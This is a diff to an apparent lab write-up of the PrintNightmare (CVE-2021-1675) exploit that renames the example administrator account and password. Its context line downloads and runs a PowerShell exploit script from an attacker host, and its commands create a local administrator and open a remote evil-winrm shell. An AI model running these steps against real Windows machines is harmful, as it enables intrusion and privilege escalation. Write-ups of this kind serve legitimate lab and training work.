@@ -36,7 +36,7 @@ IEX(New-Object Net.WebClient).downloadString('http://10.10.14.7/CVE-2021-1675.ps
 Create a local administrator user in the lab:
 
 ```powershell
-Invoke-Nightmare -DriverName "Xerox" -NewUser "jordan" -NewPassword "jordan1234!$"
+Invoke-Nightmare -DriverName "Xerox" -NewUser "lab-admin" -NewPassword "Use-A-Strong-Temporary-Password!"
 ```
 
 <figure><img src="../../.gitbook/assets/image (1185).png" alt="Invoke-Nightmare creating a local administrator user"><figcaption></figcaption></figure>
@@ -45,8 +45,8 @@ Invoke-Nightmare -DriverName "Xerox" -NewUser "jordan" -NewPassword "jordan1234!
 
 ## Connect
 
-```powershell
-evil-winrm -i 10.10.11.106 -u 'jordan' -p 'jordan1234!$'
+```bash
+evil-winrm -i 10.10.11.106 -u 'lab-admin' -p 'Use-A-Strong-Temporary-Password!'
 ```
 
 <figure><img src="../../.gitbook/assets/image (1186).png" alt="Evil-WinRM connection with the created administrator account"><figcaption></figcaption></figure>
